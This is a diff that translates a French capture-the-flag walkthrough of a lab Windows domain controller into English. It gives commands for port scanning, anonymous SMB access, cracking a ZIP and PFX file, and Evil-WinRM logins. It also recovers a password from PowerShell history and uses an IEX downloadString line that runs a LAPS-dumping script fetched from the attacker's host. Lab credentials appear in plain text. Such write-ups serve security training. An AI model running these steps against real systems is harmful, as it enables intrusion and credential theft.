@@ -37,19 +37,19 @@ layout:
 
 ## Reconnaissance: <a href="#reconnaissance" id="reconnaissance"></a>
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.<br>
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.<br>
 
 <figure><img src="../../../.gitbook/assets/image (2106).png" alt=""><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2107).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.152 -oG allPorts
@@ -57,13 +57,13 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.152 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1615).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractport :**\
-Utilisation de la fonction extractport pour afficher de manière synthétique les ports ouverts et les copier dans le presse-papiers.
+**Analysis of open ports with extractport:**\
+Using the extractport function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (1616).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap :**\
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+**Port Version Scan with Nmap :**\
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p53,88,135,139,389,445,464,593,636,3268,3269,5986,9389,49667,49673,49674,49726,59126 10.10.11.152 -oN targeted
@@ -71,15 +71,15 @@ nmap -sCV -p53,88,135,139,389,445,464,593,636,3268,3269,5986,9389,49667,49673,49
 
 <figure><img src="../../../.gitbook/assets/image (1617).png" alt=""><figcaption></figcaption></figure>
 
-#### Configuration du fichier /etc/hosts pour la résolution DNS.
+#### Configuration of /etc/hosts file for DNS resolution.
 
 <figure><img src="../../../.gitbook/assets/image (1619).png" alt=""><figcaption></figcaption></figure>
 
-## **Énumération et Exploitation:**
+## **List and exploitation:**
 
 ### Identification du nom de la machine et du domaine :
 
-Utilisation de CrackMapExec pour identifier le nom de la machine et son domaine.
+Using CrackMapExec to identify the name of the machine and its domain.
 
 ```bash
 crackmapexec smb 10.10.11.152
@@ -87,9 +87,9 @@ crackmapexec smb 10.10.11.152
 
 <figure><img src="../../../.gitbook/assets/image (1618).png" alt=""><figcaption></figcaption></figure>
 
-### Énumération des fichiers partagés avec SMB :
+### List shared files with SMB:
 
-Utilisation de smbclient et smbmap pour énumérer les fichiers partagés.
+Using smbclient and smbmap to list shared files.
 
 ```bash
 smbclient -L 10.10.11.152 -N
@@ -103,9 +103,9 @@ smbmap -H 10.10.11.152 -u 'null'
 
 <figure><img src="../../../.gitbook/assets/image (1621).png" alt=""><figcaption></figcaption></figure>
 
-### **Accès au dossier partagé et découverte d'un fichier ZIP protégé par mot de passe**
+### **Access to shared folder and discovery of password protected ZIP file**
 
-Exploration et identification des fichiers dans le dossier partagé, révélant un fichier ZIP protégé.
+Exploration and identification of files in the shared folder, revealing a protected ZIP file.
 
 ```bash
 smbclient //10.10.11.152/Shares -N
@@ -113,9 +113,9 @@ smbclient //10.10.11.152/Shares -N
 
 <figure><img src="../../../.gitbook/assets/image (1624).png" alt=""><figcaption></figcaption></figure>
 
-### **Crack du fichier ZIP avec fcrackzip**
+### **ZIP file crack with fcrackzip**
 
-Utilisation de fcrackzip pour tenter de trouver le mot de passe du fichier ZIP.
+Using fcrackzip to try to find the ZIP file password.
 
 ```bash
 fcrackzip -v -u -D -p /usr/share/wordlists/rockyou.txt winrm_backup.zip
@@ -123,7 +123,7 @@ fcrackzip -v -u -D -p /usr/share/wordlists/rockyou.txt winrm_backup.zip
 
 <figure><img src="../../../.gitbook/assets/image (1625).png" alt=""><figcaption></figcaption></figure>
 
-### **Extraction du fichier .PFX**
+### **Extraction from.PFX file**
 
 <figure><img src="../../../.gitbook/assets/image (1627).png" alt=""><figcaption></figcaption></figure>
 
@@ -133,9 +133,9 @@ openssl pkcs12 -in legacyy_dev_auth.pfx -nocerts -out priv-key.pem -nodes
 
 <figure><img src="../../../.gitbook/assets/image (1628).png" alt=""><figcaption></figcaption></figure>
 
-### **Crack du mot de passe fichier .PFX:**
+### **Crack.PFX file password:**
 
-#### Pour cracker à un fichier pfx en craquant le mot de passe, on utilisera l'outil crackpkcs12.
+#### To crack a pfx file by cracking the password, the crackpkcs12 tool will be used.
 
 {% embed url="https://github.com/crackpkcs12/crackpkcs12" %}
 
@@ -145,13 +145,13 @@ crackpkcs12 -d /usr/share/wordlists/rockyou.txt legacyy_dev_auth.pfx
 
 <figure><img src="../../../.gitbook/assets/image (1630).png" alt=""><figcaption></figcaption></figure>
 
-### **Obtention de la clé privée et du certificat à partir du fichier .PFX**
+### **Get private key and certificate from file. PFX**
 
-Récupération de la clé privée
+Recovery of private key
 
 <figure><img src="../../../.gitbook/assets/image (1632).png" alt=""><figcaption></figcaption></figure>
 
-Récupération du certificat
+Recovery of certificate
 
 ```bash
 openssl pkcs12 -in legacyy_dev_auth.pfx -nokeys -out certificate.pem
@@ -159,7 +159,7 @@ openssl pkcs12 -in legacyy_dev_auth.pfx -nokeys -out certificate.pem
 
 <figure><img src="../../../.gitbook/assets/image (1633).png" alt=""><figcaption></figcaption></figure>
 
-### **Connexion SSL avec Evil-WinRM en utilisant la clé privée et le certificat**
+### **SSL connection with Evil-WinRM using private key and certificate**
 
 <figure><img src="../../../.gitbook/assets/image (1634).png" alt=""><figcaption></figcaption></figure>
 
@@ -169,7 +169,7 @@ evil-winrm -i 10.10.11.152 -c certificate.pem -k priv-key.pem -S
 
 <figure><img src="../../../.gitbook/assets/image (1635).png" alt=""><figcaption></figcaption></figure>
 
-### **Obtention de la première flag**
+### **Get first flag**
 
 Acquisition du premier flag "user.txt"
 
@@ -177,19 +177,19 @@ Acquisition du premier flag "user.txt"
 
 ## Privilege Escalation:
 
-**Liste des utilisateurs et des privilèges du DC avec net users et whoami /priv**
+**List of DC users and privileges with net users and whoami /priv**
 
-Identification des utilisateurs et des privilèges sur le contrôleur de domaine.
+Identification of users and privileges on the domain controller.
 
 <figure><img src="../../../.gitbook/assets/image (1637).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1638).png" alt=""><figcaption></figcaption></figure>
 
-#### **Analyse des groupes d'utilisateur et découverte de l'appartenance de l'utilisateur "svc\_deploy" au groupe "LAPS\_Readers"**
+#### **Analysis of user groups and discovery of user membership "svc\ deploy" in the group "LAPS\ Readers"**
 
 <figure><img src="../../../.gitbook/assets/image (1639).png" alt=""><figcaption></figcaption></figure>
 
-#### **Obtention du mot de passe de l'utilisateur "svc\_deploy" en lisant l'historique PowerShell**
+#### **Get user password "svc\ deploy" by reading the PowerShell history**
 
 ```bash
 type AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt
@@ -197,9 +197,9 @@ type AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history
 
 <figure><img src="../../../.gitbook/assets/image (1640).png" alt=""><figcaption></figcaption></figure>
 
-### **Validation du mot de passe avec CrackMapExec**
+### **Password validation with CrackMapExec**
 
-Confirmation de la validité du mot de passe obtenu en utilisant CrackMapExec.
+Confirmation of password validity obtained using CrackMapExec.
 
 ```bash
 crackmapexec smb 10.10.11.152 -u 'svc_deploy' -p 'E3R$Q62^12p7PLlC%KWaxuaV'
@@ -207,20 +207,20 @@ crackmapexec smb 10.10.11.152 -u 'svc_deploy' -p 'E3R$Q62^12p7PLlC%KWaxuaV'
 
 <figure><img src="../../../.gitbook/assets/image (1641).png" alt=""><figcaption></figcaption></figure>
 
-### **Connexion avec Evil-WinRM en utilisant les identifiants de l'utilisateur "svc\_deploy"**
+### **Login to Evil-WinRM using the user credentials "svc\ deploy"**
 
-Connexion au système distant en utilisant les identifiants de l'utilisateur "svc\_deploy" avec Evil-WinRM.
+Connecting to the remote system using the user credentials "svc\ deploy" with Evil-WinRM.
 
 <pre class="language-bash"><code class="lang-bash"><strong>evil-winrm -i 10.10.11.152 -u 'svc_deploy' -p 'E3R$Q62^12p7PLlC%KWaxuaV' -S
 </strong></code></pre>
 
 <figure><img src="../../../.gitbook/assets/image (1609).png" alt=""><figcaption></figcaption></figure>
 
-### **Utilisation de Get-LAPSPasswords pour extraire les mots de passe**
+### **Use of Get-LAPSPasswords to extract passwords**
 
 {% embed url="https://github.com/kfosaaen/Get-LAPSPasswords" %}
 
-#### **Téléchargement du script Get-LAPSPasswords**
+#### **Download the Get-LAPSPasswords script**
 
 ```bash
 python3 -m http.server 80
@@ -232,13 +232,13 @@ IEX(New-object Net.WebClient).downloadString('http://10.10.16.4/Get-LAPSPassword
 
 <figure><img src="../../../.gitbook/assets/image (1610).png" alt=""><figcaption></figcaption></figure>
 
-### **Exécution du script et récupération des mots de passe administratifs**
+### **Script execution and recovery of administrative passwords**
 
 <figure><img src="../../../.gitbook/assets/image (1611).png" alt=""><figcaption></figcaption></figure>
 
-### **Validation du mot de passe administrateur avec CrackMapExec**
+### **Administration password validation with CrackMapExec**
 
-Confirmation de la validité du mot de passe obtenu en utilisant CrackMapExec de l'user Administrator.
+Confirmation of password validity obtained using CrackMapExec from the User Administrator.
 
 ```basic
 crackmapexec smb 10.10.11.152 -u 'Administrator' -p '32x3WwoM$8}nr+jw0Z(wz)[@'
@@ -246,9 +246,9 @@ crackmapexec smb 10.10.11.152 -u 'Administrator' -p '32x3WwoM$8}nr+jw0Z(wz)[@'
 
 <figure><img src="../../../.gitbook/assets/image (1612).png" alt=""><figcaption></figcaption></figure>
 
-### **Connexion finale avec Evil-WinRM en utilisant les identifiants de l'administrateur**
+### **Final connection with Evil-WinRM using administrator IDs**
 
-Connexion finale au système avec les identifiants administratifs via Evil-WinRM.
+Final connection to the system with administrative credentials via Evil-WinRM.
 
 ```bash
 evil-winrm -i 10.10.11.152 -u 'Administrator' -p '32x3WwoM$8}nr+jw0Z(wz)[@' -S
